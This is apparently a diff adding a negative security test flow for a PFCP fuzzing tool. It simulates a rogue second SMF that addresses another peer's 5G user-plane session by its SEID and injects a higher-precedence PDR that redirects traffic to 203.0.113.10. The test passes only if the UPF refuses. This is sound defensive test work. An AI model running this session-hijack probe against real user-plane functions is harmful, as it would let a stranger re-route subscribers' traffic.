@@ -1,0 +1,272 @@
+# NEGATIVE / pentest - a SECOND N4 peer modifies another peer's session by its
+# SEID, reusing that session's PDR ID with a higher precedence and its own FAR.
+#
+# 3GPP TS 29.244 §6.2.6 (a PFCP association is per CP node), §7.2.2.4.2
+# (a message is bound to the session named by the SEID in the header), §7.5.4
+# (Session Modification), §8.2.36 (PDR ID, unique within a session), §8.2.11
+# (Precedence: the lower the value, the higher the precedence), §8.2.1 (Cause).
+# PFCP carries no per-message authentication of the CP peer (TS 33.501
+# §5.9.3), so a UP function identifies the target session by the SEID alone. A
+# peer that learns or guesses another peer's UP F-SEID can address that
+# session. A UP function that still confines a session's rules to one owner
+# refuses a Create PDR whose ID already exists in the session: the rule cannot
+# be stored, so Cause "Rule creation/modification Failure" (value 73) with the
+# Failed Rule ID (§8.2.80), and the owner's forwarding is unchanged. A UP
+# function that overwrites the existing PDR with the second peer's higher
+# precedence and FAR has let a stranger re-point the owner's traffic: the
+# duplicate-PDR hijack.
+#
+# This extends smf_pfcp_session_modify_foreign_seid, which sends a modification
+# on a SEID the UP function never gave (expecting "Session context not found"):
+# here the SEID is a REAL session's (the owner's), so the message reaches a
+# valid session and the defence is PDR-ID uniqueness, not SEID lookup. Related
+# public work, cited as background only: the implicit-trust study of core user
+# planes (USENIX Security 2026, arXiv 2607.10315).
+#
+# Runik plays both CP peers (env smf-owner and smf-attacker, distinct Node IDs
+# and associations). The owner establishes a session; Runik learns its UP
+# F-SEID and feeds it to the attacker's modification via the `seid` send-param.
+# Against a real UP function a stranger would enumerate or guess that SEID;
+# here Runik shares it so the probe is deterministic.
+#
+# ORACLE
+# ------
+#   rejected  - the attacker's modification is answered "Rule creation/
+#               modification Failure", and the OWNER can still operate its
+#               session afterwards (a Session Deletion by the owner is
+#               accepted). PASS.
+#   tolerated - no answer to the attacker's modification; the owner's following
+#               Session Deletion is still accepted, so the UP function is up
+#               but gave no Cause. The flow claims `rejected`, so this is a soft
+#               fail the report tells apart from a crash.
+#   failed    - setup trouble, or the owner's session no longer answers after
+#               the probe.
+#
+# A UP function that answers the attacker's modification "Request accepted"
+# fails the Cause check and the run is red: that is the hijack.
+#
+# Needs a Runik with the `seid` send-param and the two-peer environment.
+# category: negative.
+
+kind: flow
+name: smf_pfcp_session_modify_cross_session_pdr
+description: A second N4 peer modifies another peer's session by SEID, reusing its PDR ID; UPF must refuse
+category: negative
+finding:
+  class: session-hijack
+  attacker: rogue-smf
+  clause: "TS 29.244 §7.2.2.4.2 / §8.2.36 - a second peer's Create PDR reusing an owner session's PDR ID"
+  # The UE is in wait_attacker_modify when the attacker's modification is
+  # answered and the Cause check runs; a failing check fails the UE there
+  # without entering the target state. A failure before the probe (an
+  # association or the owner session never coming up) is setup trouble and must
+  # read inconclusive.
+  fires_on: [wait_attacker_modify]
+type: client
+protocol: pfcp
+nf: smf
+
+initial_state: idle
+final_states:
+  - rejected
+  - tolerated
+  - failed
+
+states:
+  idle:
+    transitions:
+      - event: Start
+        target: wait_assoc_owner
+        actions:
+          - type: send
+            message: PFCPAssociationSetupRequest
+            nf: smf-owner
+
+  wait_assoc_owner:
+    on_timeout:
+      duration: 5s
+      target: failed
+    transitions:
+      - event: pfcp.PFCPAssociationSetupResponse
+        target: wait_session_owner
+        actions:
+          - type: check
+            field: pfcp.cause
+            op: equals
+            expected: "Request accepted"
+          - type: send
+            message: PFCPSessionEstablishmentRequest
+            nf: smf-owner
+            message_body: |
+              {
+                "create_pdr": [
+                  {
+                    "pdr_id": {"value": 1},
+                    "precedence": {"value": 255},
+                    "pdi": {
+                      "source_interface": 1,
+                      "local_f_teid": {"ch": true, "v4": true}
+                    },
+                    "outer_header_removal": {"description": 0},
+                    "far_id": {"value": 1}
+                  }
+                ],
+                "create_far": [
+                  {
+                    "far_id": {"value": 1},
+                    "apply_action": {"flags": 2},
+                    "forwarding_parameters": {
+                      "destination_interface": 2
+                    }
+                  }
+                ]
+              }
+
+  wait_session_owner:
+    on_timeout:
+      duration: 5s
+      target: failed
+    transitions:
+      - event: pfcp.PFCPSessionEstablishmentResponse
+        target: wait_assoc_attacker
+        actions:
+          - type: check
+            field: pfcp.cause
+            op: equals
+            expected: "Request accepted"
+          # Learn the owner session's UP F-SEID so the attacker can address it.
+          - type: extract
+            extracts:
+              - { field: "pfcp.up_f_seid.seid", store: owner_seid }
+          - type: send
+            message: PFCPAssociationSetupRequest
+            nf: smf-attacker
+
+  wait_assoc_attacker:
+    on_timeout:
+      duration: 5s
+      target: failed
+    transitions:
+      - event: pfcp.PFCPAssociationSetupResponse
+        target: wait_attacker_modify
+        actions:
+          - type: check
+            field: pfcp.cause
+            op: equals
+            expected: "Request accepted"
+          # On the OWNER's SEID, create a PDR reusing the owner's PDR ID 1 at a
+          # higher precedence (100 < 255) pointing at the attacker's own FAR 2.
+          - type: send
+            message: PFCPSessionModificationRequest
+            nf: smf-attacker
+            params:
+              seid: "{{vars.owner_seid}}"
+            message_body: |
+              {
+                "create_pdr": [
+                  {
+                    "pdr_id": {"value": 1},
+                    "precedence": {"value": 100},
+                    "pdi": {
+                      "source_interface": 1,
+                      "local_f_teid": {"ch": true, "v4": true}
+                    },
+                    "outer_header_removal": {"description": 0},
+                    "far_id": {"value": 2}
+                  }
+                ],
+                "create_far": [
+                  {
+                    "far_id": {"value": 2},
+                    "apply_action": {"flags": 2},
+                    "forwarding_parameters": {
+                      "destination_interface": 1,
+                      "outer_header_creation": {
+                        "description": 256,
+                        "teid": "{{$b64_u32 49374}}",
+                        "ipv4_address": "{{$b64_ipv4 \"203.0.113.10\"}}"
+                      }
+                    }
+                  }
+                ]
+              }
+
+  wait_attacker_modify:
+    # No answer: have the owner delete its session to tell a silent drop (UP
+    # function alive, owner session intact) from a crash (no answer at all).
+    on_timeout:
+      duration: 5s
+      target: wait_drop_owner_delete
+      actions:
+        - type: send
+          message: PFCPSessionDeletionRequest
+          nf: smf-owner
+    transitions:
+      - event: pfcp.PFCPSessionModificationResponse
+        target: settle_rejected
+        actions:
+          - type: check
+            field: pfcp.cause
+            op: equals
+            expected: "Rule creation/modification Failure"
+
+  settle_rejected:
+    on_timeout:
+      duration: 100ms
+      target: verify_owner
+      actions:
+        - type: send
+          message: PFCPSessionDeletionRequest
+          nf: smf-owner
+
+  # The owner still operates its own session: its Session Deletion is accepted.
+  verify_owner:
+    on_timeout:
+      duration: 5s
+      target: failed
+    transitions:
+      - event: pfcp.PFCPSessionDeletionResponse
+        target: rejected
+        actions:
+          - type: check
+            field: pfcp.cause
+            op: equals
+            expected: "Request accepted"
+
+  wait_drop_owner_delete:
+    on_timeout:
+      duration: 5s
+      target: failed
+    transitions:
+      - event: pfcp.PFCPSessionDeletionResponse
+        target: tolerated
+        actions:
+          - type: check
+            field: pfcp.cause
+            op: equals
+            expected: "Request accepted"
+
+any_state_transitions:
+  - event: Error
+    target: failed
+
+# END-OF-FLOW ASSERTIONS. The flow claims the attacker's cross-session
+# modification was refused with the mandated Cause and the owner session
+# survived.
+final_checks:
+  - name: the flow reached `rejected`
+    metric: final_state_counts.rejected
+    op: equals
+    value: 1
+  - name: the attacker sent one Session Modification
+    metric: msg_types.tx.pfcp.PFCPSessionModificationRequest
+    op: equals
+    value: 1
+  - name: a Session Modification Response arrived
+    metric: rx_events.pfcp.PFCPSessionModificationResponse
+    op: greater_or_equal
+    value: 1
+  - name: no check failed
+    metric: checks_failed
+    op: equals
+    value: 0
